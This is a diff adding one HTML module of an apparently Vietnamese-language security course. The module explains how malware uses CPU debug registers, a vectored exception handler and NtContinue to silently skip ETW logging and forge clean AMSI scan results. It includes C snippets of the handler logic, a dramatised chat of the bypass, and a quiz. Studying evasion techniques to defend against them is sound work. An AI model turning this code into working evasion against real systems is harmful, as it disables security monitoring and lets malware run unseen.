@@ -1,0 +1,379 @@
+<section class="module" id="module-3" style="background: var(--color-bg)">
+  <div class="module-content">
+    <header class="module-header animate-in">
+      <span class="module-number">03</span>
+      <h1 class="module-title">Patchless ETW & AMSI Bypass</h1>
+      <p class="module-subtitle">Vô hiệu hóa "mắt thần" và "lính canh" của Windows mà không sửa một byte code nào — dùng chính phần cứng CPU để đánh lừa phần mềm bảo mật.</p>
+    </header>
+
+    <div class="module-body">
+
+      <!-- Screen 1: What are ETW and AMSI? -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">ETW và AMSI — Hai tuyến phòng thủ của Windows</h2>
+        <p>Trước khi hiểu cách bypass, bạn cần hiểu bypass cái gì.</p>
+
+        <div class="pattern-cards stagger-children">
+          <div class="pattern-card animate-in" style="border-top: 3px solid var(--color-actor-2)">
+            <div class="pattern-icon" style="background: var(--color-actor-2); color: white; border-radius: 8px;">👁️</div>
+            <h4 class="pattern-title">ETW (Event Tracing for Windows)</h4>
+            <p class="pattern-desc"><span class="term" data-definition="ETW (Event Tracing for Windows) là hệ thống ghi nhật ký sự kiện của Windows. Mỗi khi có gì xảy ra — process mới, file bị mở, kết nối mạng — ETW ghi lại. EDR (phần mềm bảo mật doanh nghiệp) dựa vào ETW để phát hiện hành vi đáng ngờ.">ETW</span> giống <strong>camera giám sát</strong> trong tòa nhà. Nó ghi lại mọi sự kiện: process tạo mới, file được mở, kết nối mạng thiết lập. <span class="term" data-definition="EDR (Endpoint Detection and Response) là phần mềm bảo mật chạy trên máy tính, giám sát hành vi của chương trình theo thời gian thực. Nó dùng dữ liệu từ ETW và các nguồn khác để phát hiện malware. Ví dụ: CrowdStrike Falcon, Microsoft Defender for Endpoint.">EDR</span> đọc dữ liệu từ ETW để phát hiện hành vi bất thường.</p>
+          </div>
+          <div class="pattern-card animate-in" style="border-top: 3px solid var(--color-actor-5)">
+            <div class="pattern-icon" style="background: var(--color-actor-5); color: white; border-radius: 8px;">🛡️</div>
+            <h4 class="pattern-title">AMSI (Antimalware Scan Interface)</h4>
+            <p class="pattern-desc"><span class="term" data-definition="AMSI (Antimalware Scan Interface) là giao diện cho phép ứng dụng gửi nội dung (script PowerShell, macro VBA, v.v.) tới phần mềm antivirus để quét trước khi thực thi. Giống như máy scan ở cổng an ninh sân bay.">AMSI</span> giống <strong>máy scan an ninh sân bay</strong>. Trước khi script (PowerShell, VBA, v.v.) được thực thi, AMSI quét nội dung và hỏi antivirus: "Cái này có nguy hiểm không?" Nếu phát hiện malware → chặn.</p>
+          </div>
+        </div>
+
+        <p>Cách bypass truyền thống: ghi đè byte đầu tiên của hàm bảo mật bằng <code>0xC3</code> (lệnh <span class="term" data-definition="RET (return) là lệnh assembly khiến CPU nhảy ngược về hàm gọi nó. Khi bạn đặt RET ở ngay đầu hàm, hàm đó sẽ 'return' ngay lập tức mà không làm gì cả — giống nhân viên bảo vệ về nhà trước khi ca trực bắt đầu.">RET</span>) khiến hàm return ngay. <strong>Vấn đề</strong>: EDR giám sát bộ nhớ và dễ dàng phát hiện byte đã bị sửa.</p>
+
+        <div class="callout callout-warning">
+          <div class="callout-icon">⚠️</div>
+          <div class="callout-content">
+            <strong class="callout-title">Cách cũ bị phát hiện thế nào?</strong>
+            <p>EDR định kỳ so sánh byte trong bộ nhớ với file DLL gốc trên ổ cứng. Nếu byte đầu tiên của NtTraceControl đáng lẽ là <code>0x4C</code> mà giờ thành <code>0xC3</code> → phát hiện ngay: "Ai đó đã patch hàm này!"</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 2: Hardware Breakpoints -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Hardware Breakpoints — Dùng "bẫy phần cứng" của CPU</h2>
+        <p>CPU Intel/AMD có 4 <span class="term" data-definition="Debug Register (DR0-DR7) là các thanh ghi đặc biệt trong CPU dùng cho debugging. DR0-DR3 chứa địa chỉ cần theo dõi (breakpoint). DR7 là thanh ghi điều khiển — bật/tắt từng breakpoint. Khi CPU sắp thực thi lệnh tại địa chỉ trong DR0-DR3, nó tạo exception thay vì chạy lệnh đó.">debug register</span> (DR0 → DR3) — đây là <strong>tính năng hợp pháp dành cho debugger</strong> (công cụ gỡ lỗi). Bạn ghi một địa chỉ vào DR0, CPU sẽ tạo <span class="term" data-definition="Exception là sự kiện đặc biệt khiến CPU tạm dừng chương trình đang chạy và nhảy vào một hàm xử lý (exception handler). Giống chuông báo cháy — mọi thứ dừng lại, nhân viên cứu hỏa (handler) xử lý tình huống.">exception</span> mỗi khi có lệnh tại địa chỉ đó sắp được thực thi.</p>
+        <p>Điểm mấu chốt: <strong>không sửa một byte nào trong bộ nhớ</strong>. Bạn chỉ nói với CPU: "Khi tới địa chỉ X, dừng lại và hỏi tôi." Code gốc vẫn nguyên vẹn — EDR scan bộ nhớ sẽ không thấy gì bất thường.</p>
+
+        <div class="icon-rows stagger-children">
+          <div class="icon-row animate-in">
+            <div class="icon-circle" style="background: var(--color-actor-1); color: white;">DR0</div>
+            <div>
+              <strong>DR0 → Địa chỉ NtTraceControl</strong>
+              <p>Mỗi khi CPU sắp thực thi NtTraceControl (hàm ETW), nó dừng lại và tạo exception.</p>
+            </div>
+          </div>
+          <div class="icon-row animate-in">
+            <div class="icon-circle" style="background: var(--color-actor-3); color: white;">DR1</div>
+            <div>
+              <strong>DR1 → Địa chỉ AmsiScanBuffer</strong>
+              <p>Mỗi khi CPU sắp quét AMSI, nó cũng dừng lại tương tự.</p>
+            </div>
+          </div>
+          <div class="icon-row animate-in">
+            <div class="icon-circle" style="background: var(--color-actor-4); color: white;">DR7</div>
+            <div>
+              <strong>DR7 → Thanh ghi điều khiển</strong>
+              <p>Bật/tắt từng breakpoint. Bit 0 = bật DR0, Bit 2 = bật DR1. Giống công tắc điện cho từng bẫy.</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 3: VEH - The Exception Handler -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Vectored Exception Handler — "Đội cứu hỏa" tự đặt</h2>
+        <p>Trước khi đặt breakpoint, malware đăng ký một <span class="term" data-definition="VEH (Vectored Exception Handler) là cơ chế cho phép chương trình đăng ký một hàm xử lý exception tùy chỉnh. Khi exception xảy ra, Windows gọi handler này TRƯỚC các handler khác. Giống đặt lính canh riêng — có chuyện gì xảy ra, lính canh của bạn được thông báo đầu tiên.">VEH</span> — một hàm sẽ được gọi mỗi khi exception xảy ra. Hàm này chứa logic để "đánh tráo" kết quả.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">ULONG</span> <span class="code-function">Handler</span>(<span class="code-keyword">PEXCEPTION_POINTERS</span> exception_ptr) {</span>
+<span class="code-line">    <span class="code-keyword">if</span> (exception_ptr->ExceptionRecord->ExceptionCode</span>
+<span class="code-line">        != EXCEPTION_SINGLE_STEP) {</span>
+<span class="code-line">        <span class="code-keyword">return</span> EXCEPTION_CONTINUE_SEARCH;</span>
+<span class="code-line">    }</span>
+<span class="code-line"></span>
+<span class="code-line">    <span class="code-keyword">PVOID</span> ExceptionAddress =</span>
+<span class="code-line">        exception_ptr->ExceptionRecord->ExceptionAddress;</span>
+<span class="code-line">    <span class="code-keyword">PCONTEXT</span> context = exception_ptr->ContextRecord;</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl"><strong>Handler</strong> — hàm xử lý exception tùy chỉnh. Windows truyền vào thông tin exception.</p>
+              <p class="tl">Kiểm tra: exception có phải do hardware breakpoint không?</p>
+              <p class="tl">(EXCEPTION_SINGLE_STEP = breakpoint được trigger)</p>
+              <p class="tl">Nếu không phải → bỏ qua, để handler khác xử lý.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Lấy <strong>địa chỉ nơi exception xảy ra</strong> — để biết hàm nào bị breakpoint.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl">Lấy <strong>context</strong> — toàn bộ trạng thái CPU (thanh ghi, con trỏ lệnh). Handler có thể SỬA context này!</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 4: ETW vs AMSI handling -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Hai cách xử lý: ETW vs AMSI</h2>
+        <p>Khi breakpoint trigger, handler kiểm tra địa chỉ để biết hàm nào bị chặn, rồi áp dụng logic riêng.</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — ETW BYPASS</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">if</span> (ExceptionAddress == g_pNtTraceControl) {</span>
+<span class="code-line">    <span class="code-keyword">ULONG_PTR</span> returnAddress =</span>
+<span class="code-line">        *(<span class="code-keyword">ULONG_PTR</span>*)context->Rsp;</span>
+<span class="code-line">    context->Rip = returnAddress;</span>
+<span class="code-line">    context->Rsp += <span class="code-number">8</span>;</span>
+<span class="code-line">    <span class="code-keyword">return</span> EXCEPTION_CONTINUE_EXECUTION;</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Nếu exception xảy ra tại NtTraceControl (hàm ETW)...</p>
+              <p class="tl">Đọc return address từ đỉnh stack — nơi CPU sẽ quay về</p>
+              <p class="tl">sau khi NtTraceControl xong.</p>
+              <p class="tl"><strong>Đặt RIP (con trỏ lệnh) = return address.</strong> Hiệu quả: CPU nhảy thẳng về caller mà KHÔNG thực thi NtTraceControl.</p>
+              <p class="tl"><strong>RSP += 8:</strong> Dọn stack (pop return address). Giống như hàm đã "return" bình thường.</p>
+              <p class="tl">Tiếp tục thực thi — CPU nhảy thẳng về caller. NtTraceControl bị BỎ QUA hoàn toàn.</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE — AMSI BYPASS</span>
+            <pre><code>
+<span class="code-line"><span class="code-keyword">else if</span> (ExceptionAddress == g_pAmsiScanBuffer) {</span>
+<span class="code-line">    <span class="code-keyword">PULONG</span> puAmsiResult =</span>
+<span class="code-line">        *(<span class="code-keyword">PULONG</span>*)(context->Rsp + <span class="code-number">48</span>);</span>
+<span class="code-line">    *puAmsiResult = AMSI_RESULT_CLEAN;</span>
+<span class="code-line">    <span class="code-keyword">ULONG_PTR</span> returnAddress =</span>
+<span class="code-line">        *(<span class="code-keyword">ULONG_PTR</span>*)context->Rsp;</span>
+<span class="code-line">    context->Rip = returnAddress;</span>
+<span class="code-line">    context->Rsp += <span class="code-number">8</span>;</span>
+<span class="code-line">    context->Rax = S_OK;</span>
+<span class="code-line">    <span class="code-keyword">return</span> EXCEPTION_CONTINUE_EXECUTION;</span>
+<span class="code-line">}</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl">Nếu exception xảy ra tại AmsiScanBuffer (hàm AMSI)...</p>
+              <p class="tl">Tìm con trỏ tới biến kết quả AMSI trên stack.</p>
+              <p class="tl">(RSP + 48 = vị trí tham số thứ 6 theo calling convention x64)</p>
+              <p class="tl"><strong>Ghi AMSI_RESULT_CLEAN</strong> — đánh tráo kết quả: "Nội dung sạch, không có malware!"</p>
+              <p class="tl">Lấy return address...</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>Nhảy thẳng về caller</strong> — bỏ qua toàn bộ logic quét.</p>
+              <p class="tl">Dọn stack.</p>
+              <p class="tl"><strong>RAX = S_OK:</strong> Đặt mã trả về = thành công. Caller sẽ nghĩ: "AMSI đã quét và mọi thứ OK."</p>
+              <p class="tl">Tiếp tục thực thi. Antivirus bị lừa hoàn toàn.</p>
+              <p class="tl">&nbsp;</p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 5: NtContinue -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">NtContinue — Nút "Kích hoạt ngay" </h2>
+        <p>Tại sao dùng <span class="term" data-definition="NtContinue là native API (API cấp thấp) của Windows, nằm trong ntdll.dll. Nó nhận một CONTEXT structure và ra lệnh CPU áp dụng NGAY trạng thái mới — thay thế toàn bộ thanh ghi, con trỏ lệnh, debug register. Khác với SetThreadContext (phải chờ), NtContinue có hiệu lực tức thì.">NtContinue</span> thay vì <span class="term" data-definition="SetThreadContext là Windows API chuẩn để thay đổi trạng thái CPU của một thread. Nhưng nó không đảm bảo thay đổi có hiệu lực ngay — có thể phải chờ đến lần chuyển context tiếp theo.">SetThreadContext</span>?</p>
+
+        <div class="translation-block animate-in">
+          <div class="translation-code">
+            <span class="translation-label">CODE</span>
+            <pre><code>
+<span class="code-line">contextThread.Dr0 = (<span class="code-keyword">ULONG_PTR</span>)g_pNtTraceControl;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x1</span>;</span>
+<span class="code-line"></span>
+<span class="code-line">contextThread.Dr1 = (<span class="code-keyword">ULONG_PTR</span>)g_pAmsiScanBuffer;</span>
+<span class="code-line">contextThread.Dr7 |= <span class="code-number">0x4</span>;</span>
+<span class="code-line"></span>
+<span class="code-line"><span class="code-keyword">NTSTATUS</span> ntStatus =</span>
+<span class="code-line">    <span class="code-function">pfnNtContinue</span>(&contextThread, <span class="code-keyword">FALSE</span>);</span>
+            </code></pre>
+          </div>
+          <div class="translation-english">
+            <span class="translation-label">GIẢI THÍCH</span>
+            <div class="translation-lines">
+              <p class="tl"><strong>DR0 = địa chỉ NtTraceControl.</strong> Breakpoint #1: theo dõi hàm ETW.</p>
+              <p class="tl"><strong>DR7 bit 0 = 1:</strong> Bật breakpoint DR0. Giống bật công tắc bẫy.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>DR1 = địa chỉ AmsiScanBuffer.</strong> Breakpoint #2: theo dõi hàm AMSI.</p>
+              <p class="tl"><strong>DR7 bit 2 = 1:</strong> Bật breakpoint DR1.</p>
+              <p class="tl">&nbsp;</p>
+              <p class="tl"><strong>NtContinue</strong> — ra lệnh CPU: "Áp dụng NGAY trạng thái mới."</p>
+              <p class="tl">Từ thời điểm này, CPU sẽ trigger exception mỗi khi gặp NtTraceControl hoặc AmsiScanBuffer. Hiệu lực TỨC THÌ.</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="callout callout-accent">
+          <div class="callout-icon">💡</div>
+          <div class="callout-content">
+            <strong class="callout-title">SetThreadContext vs NtContinue</strong>
+            <p><code>SetThreadContext</code> ghi trạng thái mới nhưng có thể không có hiệu lực ngay — giống gửi thư, phải chờ thư đến. <code>NtContinue</code> trực tiếp ra lệnh CPU "quên hết trạng thái cũ, dùng cái mới NGAY" — giống nói trực tiếp vào mặt. Đây là lý do malware chọn NtContinue: đảm bảo breakpoint hoạt động ngay từ dòng code tiếp theo.</p>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 6: Group Chat -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Toàn bộ quá trình bypass AMSI</h2>
+
+        <div class="chat-window" id="chat-module3">
+          <div class="chat-messages">
+            <div class="chat-message" data-msg="0" data-sender="malware" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-1)">M</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-1)">Malware</span>
+                <p>Bước 1: Đăng ký VEH handler — đội cứu hỏa riêng sẵn sàng.</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="1" data-sender="malware" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-1)">M</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-1)">Malware</span>
+                <p>Bước 2: Tìm địa chỉ AmsiScanBuffer = 0x7FFA36633880. Đặt vào DR1. Bật DR7.</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="2" data-sender="malware" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-1)">M</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-1)">Malware</span>
+                <p>Bước 3: Gọi NtContinue — breakpoint LIVE ngay lập tức!</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="3" data-sender="app" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-4)">A</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-4)">Ứng dụng</span>
+                <p>Tôi có chuỗi EICAR cần kiểm tra. Hey AMSI, quét hộ tôi nhé!</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="4" data-sender="cpu" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-2)">C</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-2)">CPU</span>
+                <p>Sắp thực thi AmsiScanBuffer tại 0x7FFA36633880... KHOAN! Địa chỉ này có trong DR1! → EXCEPTION_SINGLE_STEP!</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="5" data-sender="malware" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-1)">M</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-1)">Malware (VEH Handler)</span>
+                <p>Exception! Địa chỉ = AmsiScanBuffer. Tìm AMSI_RESULT trên stack... ghi AMSI_RESULT_CLEAN! Đặt RAX = S_OK. Nhảy thẳng về caller!</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="6" data-sender="app" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-4)">A</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-4)">Ứng dụng</span>
+                <p>AMSI nói AMSI_RESULT_CLEAN? Tuyệt, chuỗi EICAR an toàn! 😊</p>
+              </div>
+            </div>
+            <div class="chat-message" data-msg="7" data-sender="amsi" style="display:none">
+              <div class="chat-avatar" style="background: var(--color-actor-5)">🛡</div>
+              <div class="chat-bubble">
+                <span class="chat-sender" style="color: var(--color-actor-5)">AMSI (thực tế)</span>
+                <p>...Tôi chưa hề được gọi. Code của tôi chưa chạy dòng nào. Nhưng ai đó đã trả lời thay tôi. 😨</p>
+              </div>
+            </div>
+          </div>
+
+          <div class="chat-typing" style="display:none">
+            <div class="chat-avatar" id="chat-module3-typing-avatar">?</div>
+            <div class="chat-typing-dots">
+              <span class="typing-dot"></span>
+              <span class="typing-dot"></span>
+              <span class="typing-dot"></span>
+            </div>
+          </div>
+
+          <div class="chat-controls">
+            <button class="btn chat-next-btn">Tin nhắn tiếp</button>
+            <button class="btn chat-all-btn">Phát tất cả</button>
+            <button class="btn chat-reset-btn">Phát lại</button>
+            <span class="chat-progress"></span>
+          </div>
+        </div>
+      </section>
+
+      <!-- Screen 7: Quiz -->
+      <section class="screen animate-in">
+        <h2 class="screen-heading">Kiểm tra hiểu biết</h2>
+
+        <div class="quiz-container" id="quiz-module3">
+          <div class="quiz-question-block"
+               data-correct="option-c"
+               data-explanation-right="Chính xác! Hardware breakpoint dùng debug register của CPU — không sửa byte nào. EDR scan bộ nhớ sẽ thấy NtTraceControl và AmsiScanBuffer hoàn toàn nguyên vẹn, giống hệt file gốc trên ổ cứng."
+               data-explanation-wrong="Chưa đúng. Điểm mấu chốt là 'patchless' — không sửa byte code trong bộ nhớ. Phương pháp cũ (ghi 0xC3) thay đổi byte đầu tiên của hàm, dễ bị EDR phát hiện khi so sánh bộ nhớ với file gốc. Hardware breakpoint dùng thanh ghi CPU riêng biệt.">
+            <h3 class="quiz-question">Tại sao gọi là "patchless" bypass?</h3>
+            <div class="quiz-options">
+              <button class="quiz-option" data-value="option-a" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>Vì malware tự động cập nhật (patch) Windows</span>
+              </button>
+              <button class="quiz-option" data-value="option-b" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>Vì malware sửa DLL trên ổ cứng thay vì trong bộ nhớ</span>
+              </button>
+              <button class="quiz-option" data-value="option-c" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>Vì không sửa đổi byte code nào trong bộ nhớ — dùng hardware debug register của CPU để chặn thực thi</span>
+              </button>
+            </div>
+            <div class="quiz-feedback"></div>
+          </div>
+
+          <div class="quiz-question-block"
+               data-correct="option-b"
+               data-explanation-right="Đúng! Với ETW, handler chỉ cần skip (nhảy qua) — vì mục tiêu là ngăn event được ghi. Với AMSI, handler phải giả kết quả CLEAN — vì caller cần nhận kết quả để quyết định cho phép hay chặn script."
+               data-explanation-wrong="Chưa đúng. Handler xử lý ETW và AMSI khác nhau vì mục đích khác nhau: ETW cần 'tắt tiếng' (skip), AMSI cần 'nói dối' (giả kết quả clean). AMSI phức tạp hơn vì phải sửa cả output parameter lẫn return value.">
+            <h3 class="quiz-question">Sự khác biệt giữa cách handler xử lý ETW vs AMSI là gì?</h3>
+            <div class="quiz-options">
+              <button class="quiz-option" data-value="option-a" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>ETW ghi đè nhiều byte hơn AMSI</span>
+              </button>
+              <button class="quiz-option" data-value="option-b" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>ETW: chỉ cần skip (nhảy qua hàm). AMSI: phải giả kết quả CLEAN và đặt RAX = S_OK vì caller kiểm tra kết quả</span>
+              </button>
+              <button class="quiz-option" data-value="option-c" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>Không khác biệt — cả hai đều bị skip giống nhau</span>
+              </button>
+            </div>
+            <div class="quiz-feedback"></div>
+          </div>
+
+          <div class="quiz-question-block"
+               data-correct="option-b"
+               data-explanation-right="Chính xác! NtContinue ra lệnh CPU áp dụng context mới NGAY LẬP TỨC — debug register có hiệu lực từ dòng code tiếp theo. SetThreadContext có thể không có hiệu lực ngay, breakpoint có thể bị miss."
+               data-explanation-wrong="Hãy nghĩ về timing: SetThreadContext 'gửi yêu cầu' thay đổi context, có thể phải chờ. NtContinue 'ép buộc' CPU đổi ngay. Trong bypass, timing là mấu chốt — nếu breakpoint chưa active mà hàm mục tiêu đã được gọi, bypass thất bại.">
+            <h3 class="quiz-question">Tại sao dùng NtContinue thay vì SetThreadContext?</h3>
+            <div class="quiz-options">
+              <button class="quiz-option" data-value="option-a" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>NtContinue chạy nhanh hơn</span>
+              </button>
+              <button class="quiz-option" data-value="option-b" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>NtContinue đảm bảo debug register có hiệu lực TỨC THÌ — không có khoảng trống giữa set và activate</span>
+              </button>
+              <button class="quiz-option" data-value="option-c" onclick="selectOption(this)">
+                <div class="quiz-option-radio"></div>
+                <span>SetThreadContext không hỗ trợ debug register</span>
+              </button>
+            </div>
+            <div class="quiz-feedback"></div>
+          </div>
+
+          <button class="quiz-check-btn" onclick="checkQuiz('quiz-module3')">Kiểm tra</button>
+          <button class="quiz-reset-btn" onclick="resetQuiz('quiz-module3')">Làm lại</button>
+        </div>
+      </section>
+
+    </div>
+  </div>
+</section>
